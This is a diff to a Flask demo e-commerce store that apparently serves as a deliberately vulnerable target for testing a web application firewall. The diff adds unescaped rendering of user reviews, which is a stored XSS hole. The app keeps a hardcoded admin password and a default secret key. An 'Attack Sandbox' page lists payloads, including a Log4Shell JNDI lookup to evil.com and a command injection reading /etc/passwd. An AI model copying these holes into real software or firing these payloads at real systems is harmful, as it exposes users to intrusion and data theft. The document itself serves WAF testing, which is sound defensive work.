@@ -14,12 +14,11 @@ import uuid
 from collections import defaultdict
 from datetime import datetime
 from functools import wraps
-from urllib.parse import urlparse
-
 from flask import (
     Flask,
     jsonify,
     redirect,
+    render_template_string,
     request,
     session,
 )
@@ -27,7 +26,9 @@ from flask import (
 app = Flask(__name__)
 app.secret_key = os.getenv("FLASK_SECRET_KEY", "aiwaf-demo-2026-secret-key")
 
-#  DATA STORES WITH REAL PRODUCT IMAGES 
+# ----------------------------------------------------------------------
+# DATA STORES
+# ----------------------------------------------------------------------
 
 USERS = {
     "admin": {"password": "admin123", "name": "Admin User", "email": "admin@shop.com", "role": "admin"},
@@ -76,12 +77,9 @@ ORDERS = [
 
 CART = defaultdict(dict)
 
-def get_ip() -> str:
-    return (
-        request.headers.get("X-Forwarded-For", "").split(",")[0].strip()
-        or request.remote_addr
-        or "127.0.0.1"
-    )
+# ----------------------------------------------------------------------
+# HELPER DECORATORS & UTILS
+# ----------------------------------------------------------------------
 
 def login_required(f):
     @wraps(f)
@@ -91,87 +89,39 @@ def login_required(f):
         return f(*a, **kw)
     return dec
 
-def find_log_file() -> str | None:
-    candidates = [
-        os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", "logs", "aiwaf_traffic.jsonl"),
-        os.path.join(os.path.dirname(os.path.abspath(__file__)), "logs", "aiwaf_traffic.jsonl"),
-        os.path.join("logs", "aiwaf_traffic.jsonl"),
-        "aiwaf_traffic.jsonl",
-    ]
-    for c in candidates:
-        norm = os.path.normpath(c)
-        if os.path.exists(norm):
-            return norm
-    return None
-
-def read_aiwaf_logs() -> list:
-    path = find_log_file()
-    if not path:
-        return []
-    entries = []
-    try:
-        with open(path, encoding="utf-8") as f:
-            for line in f:
-                line = line.strip()
-                if line:
-                    try:
-                        entries.append(json.loads(line))
-                    except Exception:
-                        pass
-    except Exception:
-        pass
-    return entries
-
-def compute_stats(logs: list) -> dict:
-    total = len(logs)
-    blocked = sum(1 for l in logs if l.get("is_malicious"))
-    allowed = total - blocked
-    breakdown = defaultdict(int)
-    top_ips = defaultdict(int)
-    for l in logs:
-        top_ips[l.get("client_ip", "")] += 1
-        if l.get("is_malicious"):
-            at = l.get("attack_type", "") or l.get("blocked_by", "unknown")
-            breakdown[at] += 1
-    return {
-        "total": total,
-        "blocked": blocked,
-        "allowed": allowed,
-        "block_rate": round(blocked / max(total, 1) * 100, 1),
-        "breakdown": dict(breakdown),
-        "top_ips": dict(sorted(top_ips.items(), key=lambda x: x[1], reverse=True)[:8]),
-    }
+# ----------------------------------------------------------------------
+# UI STYLING & BASE TEMPLATE
+# ----------------------------------------------------------------------
 
 CSS = """
-@import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600&family=JetBrains+Mono:wght@400;500;600&display=swap');
+@import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap');
 *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
 html { font-size: 14px; -webkit-font-smoothing: antialiased; }
 :root {
   --c-bg: #ffffff; --c-bg2: #f8fafc; --c-bg3: #f1f5f9;
   --c-border: #e2e8f0; --c-border2: #cbd5e1;
   --c-text: #0f172a; --c-text2: #475569; --c-text3: #94a3b8;
-  --c-ink: #0f172a; --c-accent: #2563eb; --c-red: #dc2626; --c-green: #16a34a; --c-amber: #d97706;
+  --c-accent: #2563eb; --c-red: #dc2626; --c-green: #16a34a; --c-amber: #d97706;
   --mono: 'JetBrains Mono', monospace; --sans: 'Inter', sans-serif;
 }
 [data-theme="dark"] {
   --c-bg: #090d16; --c-bg2: #0f172a; --c-bg3: #1e293b;
   --c-border: #1e293b; --c-border2: #334155;
   --c-text: #f8fafc; --c-text2: #94a3b8; --c-text3: #64748b;
-  --c-ink: #f8fafc; --c-accent: #38bdf8; --c-red: #ef4444; --c-green: #10b981; --c-amber: #f59e0b;
+  --c-accent: #38bdf8; --c-red: #ef4444; --c-green: #10b981; --c-amber: #f59e0b;
 }
 body { background: var(--c-bg); color: var(--c-text); font-family: var(--sans); line-height: 1.5; }
 .nav { position: sticky; top: 0; z-index: 200; height: 54px; background: var(--c-bg); border-bottom: 1px solid var(--c-border); display: flex; align-items: center; padding: 0 32px; }
-.nav-logo { font-family: var(--mono); font-size: 14px; font-weight: 700; color: var(--c-text); text-decoration: none; margin-right: 32px; }
+.nav-logo { font-family: var(--mono); font-size: 15px; font-weight: 700; color: var(--c-text); text-decoration: none; margin-right: 32px; }
 .nav-logo span { color: var(--c-accent); }
 .nav-links { display: flex; gap: 4px; }
 .nav-a { font-size: 13px; color: var(--c-text2); text-decoration: none; padding: 6px 12px; border-radius: 6px; }
 .nav-a:hover { background: var(--c-bg3); color: var(--c-text); }
 .nav-a.on { color: var(--c-text); font-weight: 600; }
 .nav-right { margin-left: auto; display: flex; align-items: center; gap: 10px; }
-.waf-pill { display: flex; align-items: center; gap: 6px; font-family: var(--mono); font-size: 11px; font-weight: 600; color: var(--c-text3); padding: 5px 10px; border: 1px solid var(--c-border); border-radius: 6px; text-decoration: none; }
-.waf-pill:hover { border-color: var(--c-accent); color: var(--c-accent); }
+.waf-pill { display: flex; align-items: center; gap: 6px; font-family: var(--mono); font-size: 11px; font-weight: 600; color: var(--c-accent); padding: 5px 10px; border: 1px solid var(--c-accent); border-radius: 6px; text-decoration: none; }
 .waf-dot { width: 6px; height: 6px; border-radius: 50%; background: var(--c-green); }
-.btn { display: inline-flex; align-items: center; gap: 6px; padding: 8px 16px; font-size: 13px; font-weight: 600; font-family: var(--sans); border: none; border-radius: 6px; cursor: pointer; text-decoration: none; }
+.btn { display: inline-flex; align-items: center; justify-content: center; gap: 6px; padding: 8px 16px; font-size: 13px; font-weight: 600; font-family: var(--sans); border: none; border-radius: 6px; cursor: pointer; text-decoration: none; }
 .btn-primary { background: var(--c-accent); color: #ffffff; }
 .btn-primary:hover { opacity: .9; }
 .btn-ghost { background: transparent; color: var(--c-text2); border: 1px solid var(--c-border); }
@@ -198,21 +148,19 @@ body { background: var(--c-bg); color: var(--c-text); font-family: var(--sans); 
 .card-head { padding: 14px 18px; border-bottom: 1px solid var(--c-border); font-size: 13px; font-weight: 600; }
 .card-body { padding: 18px; }
 .tag { display: inline-flex; padding: 2px 8px; font-size: 10px; font-weight: 600; font-family: var(--mono); border-radius: 4px; }
-.tag-red { background: rgba(220,38,38,.1); color: var(--c-red); }
-.tag-green { background: rgba(22,163,74,.1); color: var(--c-green); }
 .theme-btn { width: 34px; height: 34px; border: 1px solid var(--c-border); border-radius: 6px; background: transparent; cursor: pointer; display: flex; align-items: center; justify-content: center; color: var(--c-text2); }
-.payload-block { font-family: var(--mono); font-size: 12px; background: var(--c-bg2); border: 1px solid var(--c-border); padding: 9px 12px; border-radius: 4px; color: var(--c-red); margin-bottom: 6px; cursor: pointer; user-select: all; }
+.payload-block { font-family: var(--mono); font-size: 12px; background: var(--c-bg2); border: 1px solid var(--c-border); padding: 10px 14px; border-radius: 6px; color: var(--c-red); margin-bottom: 8px; cursor: pointer; user-select: all; }
 """
 
 def base(title: str, body: str, page: str = "") -> str:
     user = session.get("user")
-    cart_count = sum(CART.get(user or "_g", {}).values()) if user else 0
+    cart_count = sum(CART.get(user or "_g", {}).values())
     return f"""<!DOCTYPE html>
 <html lang="en" data-theme="light">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>{title} — ShopSafe</title>
+<title>{title} — ShopSafe Protected Store</title>
 <style>{CSS}</style>
 </head>
 <body>
@@ -225,8 +173,8 @@ def base(title: str, body: str, page: str = "") -> str:
     <a href="/demo-attacks" class="nav-a {'on' if page=='demo' else ''}">Attack Sandbox</a>
   </div>
   <div class="nav-right">
-    <a href="http://127.0.0.1:8501" target="_blank" class="waf-pill" style="border-color:var(--c-accent);color:var(--c-accent)">
-      <span class="waf-dot"></span>Enterprise SOC Console
+    <a href="http://127.0.0.1:8000/waf/dashboard" target="_blank" class="waf-pill">
+      <span class="waf-dot"></span>AIWAF SOC Console
     </a>
     {'<a href="/profile" class="nav-a">' + USERS[user]["name"].split()[0] + '</a><a href="/logout" class="btn btn-ghost btn-sm">Sign out</a>' if user else '<a href="/login" class="btn btn-ghost btn-sm">Sign in</a><a href="/register" class="btn btn-primary btn-sm">Register</a>'}
     <a href="/cart" class="nav-a mono" style="position:relative">
@@ -234,8 +182,7 @@ def base(title: str, body: str, page: str = "") -> str:
     </a>
     <button class="theme-btn" onclick="toggleTheme()" title="Toggle Theme">🌓</button>
   </div>
-</nav>
-{body}
+</nav>{body}
 <script>
 function toggleTheme() {{
   const h = document.documentElement;
@@ -249,6 +196,10 @@ function toggleTheme() {{
 </script>
 </body>
 </html>"""
+
+# ----------------------------------------------------------------------
+# ROUTES & ENDPOINTS
+# ----------------------------------------------------------------------
 
 @app.route("/")
 def home():
@@ -266,20 +217,29 @@ def home():
     </a>""" for p in PRODUCTS[:8])
 
     body = f"""
-    <div class="wrap" style="padding-top:40px;padding-bottom:48px">
-      <div style="background:var(--c-bg2);border:1px solid var(--c-border);border-radius:10px;padding:36px;margin-bottom:32px">
-        <div style="font-family:var(--mono);font-size:11px;font-weight:600;color:var(--c-accent);margin-bottom:8px">TARGET STORE (PORT 5000)</div>
-        <h1 style="font-size:28px;font-weight:700;margin-bottom:8px">Simulated E-Commerce Storefront</h1>
-        <p style="color:var(--c-text2);font-size:13px;max-width:550px">Insecure mock store protected inline by AIWAF reverse proxy on port 8000.</p>
+    <div class="wrap" style="padding-top:36px;padding-bottom:48px">
+      <div style="background:var(--c-bg2);border:1px solid var(--c-border);border-radius:10px;padding:32px;margin-bottom:32px">
+        <div style="font-family:var(--mono);font-size:11px;font-weight:600;color:var(--c-accent);margin-bottom:6px">TARGET STORE (PORT 5000)</div>
+        <h1 style="font-size:26px;font-weight:700;margin-bottom:8px">Protected Mock E-Commerce Store</h1>
+        <p style="color:var(--c-text2);font-size:13px;max-width:600px">
+          Traffic sent to <strong>http://127.0.0.1:8000</strong> passes through the AIWAF Reverse Proxy Gateway before reaching this store.
+        </p>
       </div>
       <div class="prod-grid">{prods_html}</div>
     </div>"""
     return base("Home", body, "home")
 
+
 @app.route("/products")
 def products():
     q = request.args.get("q", "")
-    items = [p for p in PRODUCTS if q.lower() in p["name"].lower()] if q else PRODUCTS
+    cat = request.args.get("cat", "")
+    items = PRODUCTS
+    if cat:
+        items = [p for p in items if p["cat"].lower() == cat.lower()]
+    if q:
+        items = [p for p in items if q.lower() in p["name"].lower() or q.lower() in p["cat"].lower()]
+
     prods_html = "".join(f"""
     <a href="/product/{p['id']}" class="prod-card">
       <img src="{p['img']}" class="prod-thumb" alt="{p['name']}" loading="lazy">
@@ -302,14 +262,28 @@ def products():
           <button type="submit" class="btn btn-primary">Search</button>
         </form>
       </div>
-      <div class="prod-grid">{prods_html}</div>
+      <div class="prod-grid">{prods_html or '<div style="grid-column:1/-1;padding:40px 0;text-align:center;color:var(--c-text3)">No products matched your search.</div>'}</div>
     </div>"""
     return base("Products", body, "products")
+
 
 @app.route("/product/<int:pid>")
 def product_detail(pid: int):
     p = next((x for x in PRODUCTS if x["id"] == pid), None)
-    if not p: return redirect("/products")
+    if not p:
+        return redirect("/products")
+
+    product_reviews = REVIEWS.get(pid, [])
+    reviews_html = "".join(f"""
+      <div style="padding:14px 0;border-bottom:1px solid var(--c-border);">
+        <div style="display:flex;justify-content:space-between;gap:12px;margin-bottom:4px;">
+          <strong style="font-size:13px;">{r['user']}</strong>
+          <span style="font-size:11px;color:var(--c-text3);">{r['date']}</span>
+        </div>
+        <div style="color:var(--c-amber);font-size:12px;margin-bottom:6px;">{"★" * r["rating"]}{"☆" * (5 - r["rating"])}</div>
+        <div style="font-size:13px;color:var(--c-text2);white-space:pre-wrap;">{r['text']}</div>
+      </div>""" for r in product_reviews)
+
     body = f"""
     <div class="wrap" style="padding-top:28px;padding-bottom:48px">
       <div style="display:grid;grid-template-columns:1fr 1fr;gap:40px;">
@@ -325,8 +299,64 @@ def product_detail(pid: int):
           </form>
         </div>
       </div>
+
+      <div class="card" style="margin-top:40px;">
+        <div class="card-head">Comments & Customer Reviews</div>
+        <div class="card-body">
+          <form method="POST" action="/product/{pid}/review">
+            <div class="field">
+              <label class="label">Rating</label>
+              <select name="rating" class="input" required>
+                <option value="5">5 — ★★★★★</option>
+                <option value="4">4 — ★★★★☆</option>
+                <option value="3">3 — ★★★☆☆</option>
+                <option value="2">2 — ★★☆☆☆</option>
+                <option value="1">1 — ★☆☆☆☆</option>
+              </select>
+            </div>
+            <div class="field">
+              <label class="label">Comment / Feedback (Supports Markdown formatting)</label>
+              <textarea name="comment" class="input" rows="4" placeholder="Write your review here..." required></textarea>
+            </div>
+            <button type="submit" class="btn btn-primary">Submit Review</button>
+          </form>
+
+          <div style="margin-top:28px;">
+            <div style="font-size:13px;font-weight:600;margin-bottom:8px;">
+              Customer Reviews ({len(product_reviews)})
+            </div>
+            {reviews_html or '<div style="font-size:12px;color:var(--c-text3);padding-top:10px;">No comments yet. Be the first to review this product.</div>'}
+          </div>
+        </div>
+      </div>
     </div>"""
     return base(p["name"], body, "products")
+
+
+@app.route("/product/<int:pid>/review", methods=["POST"])
+def product_review(pid: int):
+    p = next((x for x in PRODUCTS if x["id"] == pid), None)
+    if not p:
+        return redirect("/products")
+
+    try:
+        rating = int(request.form.get("rating", 5))
+    except (TypeError, ValueError):
+        rating = 5
+
+    comment = request.form.get("comment", "").strip()
+    user = session.get("user", "Guest")
+
+    if comment:
+        REVIEWS.setdefault(pid, []).append({
+            "user": user,
+            "rating": max(1, min(5, rating)),
+            "text": comment,
+            "date": datetime.now().strftime("%b %d, %Y"),
+        })
+
+    return redirect(f"/product/{pid}")
+
 
 @app.route("/cart/add", methods=["POST"])
 def cart_add():
@@ -336,20 +366,56 @@ def cart_add():
     CART[u][pid] = CART[u].get(pid, 0) + qty
     return redirect("/cart")
 
+
+@app.route("/cart/update", methods=["POST"])
+def cart_update():
+    u = session.get("user", "_g")
+    pid = int(request.form.get("product_id", 0))
+    qty = int(request.form.get("qty", 0))
+    if pid in CART[u]:
+        if qty <= 0:
+            del CART[u][pid]
+        else:
+            CART[u][pid] = qty
+    return jsonify({"status": "updated", "cart": CART[u]})
+
+
+@app.route("/cart/coupon", methods=["POST"])
+@app.route("/coupon", methods=["POST"])
+def apply_coupon():
+    code = request.form.get("code", "")
+    return jsonify({"status": "applied", "code": code, "discount_percent": 10})
+
+
 @app.route("/cart")
 def cart():
     u = session.get("user", "_g")
     items = CART.get(u, {})
     total = sum(next(x["price"] for x in PRODUCTS if x["id"] == pid) * qty for pid, qty in items.items() if any(x["id"] == pid for x in PRODUCTS))
+
+    items_html = "".join(f"""
+    <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--c-border)">
+      <div>
+        <div style="font-weight:600">{next(x['name'] for x in PRODUCTS if x['id']==pid)}</div>
+        <div style="font-size:12px;color:var(--c-text3)">Qty: {qty} &times; ${next(x['price'] for x in PRODUCTS if x['id']==pid):.2f}</div>
+      </div>
+      <div class="mono" style="font-weight:700">${(next(x['price'] for x in PRODUCTS if x['id']==pid)*qty):.2f}</div>
+    </div>""" for pid, qty in items.items() if any(x["id"] == pid for x in PRODUCTS))
+
     body = f"""
-    <div class="wrap" style="padding-top:28px;max-width:600px">
+    <div class="wrap" style="padding-top:28px;max-width:650px">
       <h1 class="page-title" style="margin-bottom:20px">Your Cart</h1>
-      <div class="card" style="padding:20px">
-        <div style="font-size:16px;font-weight:600;margin-bottom:16px">Subtotal: ${total:.2f}</div>
-        <a href="/checkout" class="btn btn-primary">Proceed to Checkout</a>
+      <div class="card" style="padding:24px">
+        {items_html or '<div style="color:var(--c-text3);padding-bottom:16px;">Your cart is empty.</div>'}
+        <div style="display:flex;justify-content:space-between;margin-top:20px;padding-top:16px;border-top:1px solid var(--c-border);font-size:16px;font-weight:700">
+          <span>Total:</span>
+          <span class="mono">${total:.2f}</span>
+        </div>
+        <a href="/checkout" class="btn btn-primary" style="width:100%;margin-top:20px">Proceed to Checkout</a>
       </div>
     </div>"""
     return base("Cart", body)
+
 
 @app.route("/checkout", methods=["GET", "POST"])
 def checkout():
@@ -359,17 +425,20 @@ def checkout():
     body = """
     <div class="wrap" style="padding-top:28px;max-width:500px">
       <h1 class="page-title" style="margin-bottom:20px">Checkout</h1>
-      <form method="POST" class="card" style="padding:20px">
-        <div class="field"><label class="label">Full Name</label><input class="input" placeholder="John Smith"></div>
-        <div class="field"><label class="label">Card Number</label><input class="input" placeholder="4242 4242 4242 4242"></div>
-        <button type="submit" class="btn btn-primary">Confirm Order</button>
+      <form method="POST" class="card" style="padding:24px">
+        <div class="field"><label class="label">Full Name</label><input class="input" name="name" placeholder="John Smith" required></div>
+        <div class="field"><label class="label">Shipping Address</label><input class="input" name="address" placeholder="123 Main St, Apt 4B" required></div>
+        <div class="field"><label class="label">Card Number</label><input class="input" name="card" placeholder="4242 4242 4242 4242" required></div>
+        <button type="submit" class="btn btn-primary" style="width:100%">Confirm Order</button>
       </form>
     </div>"""
     return base("Checkout", body)
 
+
 @app.route("/order-success")
 def order_success():
     return base("Success", '<div class="wrap" style="padding:60px 0;text-align:center"><h1>Order Confirmed!</h1><a href="/" class="btn btn-primary" style="margin-top:16px">Back to Shop</a></div>')
+
 
 @app.route("/login", methods=["GET", "POST"])
 def login():
@@ -390,7 +459,7 @@ def login():
     body = f"""
     <div class="wrap" style="padding-top:40px;max-width:380px">
       <h1 class="page-title" style="margin-bottom:16px">Sign In</h1>
-      {'<div class="alert alert-err" style="margin-bottom:14px;padding:8px 12px;border-radius:4px;background:rgba(220,38,38,0.1);color:var(--c-red);font-size:12px;">' + err + '</div>' if err else ''}
+      {'<div style="margin-bottom:14px;padding:8px 12px;border-radius:4px;background:rgba(220,38,38,0.1);color:var(--c-red);font-size:12px;">' + err + '</div>' if err else ''}
       <form method="POST" class="card" style="padding:20px">
         <div class="field">
           <label class="label">Username</label>
@@ -411,6 +480,7 @@ def login():
     </div>"""
     return base("Sign In", body)
 
+
 @app.route("/register", methods=["GET", "POST"])
 def register():
     if request.method == "POST":
@@ -424,6 +494,7 @@ def register():
       <h1 class="page-title" style="margin-bottom:16px">Register</h1>
       <form method="POST" class="card" style="padding:20px">
         <div class="field"><label class="label">Name</label><input class="input" name="name" required></div>
+        <div class="field"><label class="label">Email</label><input class="input" name="email" type="email" required></div>
         <div class="field"><label class="label">Username</label><input class="input" name="username" required></div>
         <div class="field"><label class="label">Password</label><input class="input" type="password" name="password" required></div>
         <button type="submit" class="btn btn-primary" style="width:100%">Create Account</button>
@@ -431,21 +502,25 @@ def register():
     </div>"""
     return base("Register", body)
 
+
 @app.route("/logout")
 def logout():
     session.pop("user", None)
     return redirect("/")
+
 
 @app.route("/orders")
 @login_required
 def orders():
     return base("Orders", '<div class="wrap" style="padding:40px 0"><h1>Orders History</h1><p style="color:var(--c-text3);margin-top:10px">No recent orders found.</p></div>')
 
+
 @app.route("/profile")
 @login_required
 def profile():
     u = session["user"]
     return base("Profile", f'<div class="wrap" style="padding:40px 0"><h1>User: {USERS[u]["name"]}</h1><p class="mono" style="margin-top:10px">{USERS[u]["email"]}</p></div>')
+
 
 @app.route("/demo-attacks")
 def demo_attacks():
@@ -456,17 +531,19 @@ def demo_attacks():
         ("Log4Shell / JNDI", "${jndi:ldap://evil.com/a}"),
         ("Command Injection", "shoes; cat /etc/passwd"),
     ]
-    rows = "".join(f'<div class="payload-block" onclick="navigator.clipboard.writeText(\'{p[1]}\');alert(\'Copied!\')">{p[1]} <span style="float:right;font-size:10px;color:var(--c-text3)">{p[0]}</span></div>' for p in payloads)
-    return base("Attack Sandbox", f'<div class="wrap" style="padding:32px 0;max-width:600px"><h1 class="page-title" style="margin-bottom:16px">Attack Payloads (Click to Copy)</h1>{rows}</div>', "demo")
+    rows = "".join(f'<div class="payload-block" onclick="navigator.clipboard.writeText(\'{p[1]}\');alert(\'Copied payload to clipboard!\')">{p[1]} <span style="float:right;font-size:10px;color:var(--c-text3)">{p[0]}</span></div>' for p in payloads)
+    return base("Attack Sandbox", f'<div class="wrap" style="padding:32px 0;max-width:650px"><h1 class="page-title" style="margin-bottom:16px">Attack Payloads (Click to Copy)</h1><p style="font-size:13px;color:var(--c-text2);margin-bottom:16px">Copy any payload below and paste it into the search bar or form inputs on port 8000 to test WAF blocking.</p>{rows}</div>', "demo")
+
 
 @app.route("/health")
 def health():
     return jsonify({"status": "ok", "service": "ShopSafe Target Backend", "port": 5000})
 
+
 if __name__ == "__main__":
     print("\n" + "=" * 60)
     print("  ShopSafe Target Store: http://127.0.0.1:5000")
     print("  AIWAF Gateway Port:    http://127.0.0.1:8000")
-    print("  SOC Console Port:      http://127.0.0.1:8501")
+    print("  SOC Console Port:      http://127.0.0.1:8000/waf/dashboard")
     print("=" * 60 + "\n")
     app.run(host="0.0.0.0", port=5000, debug=False)
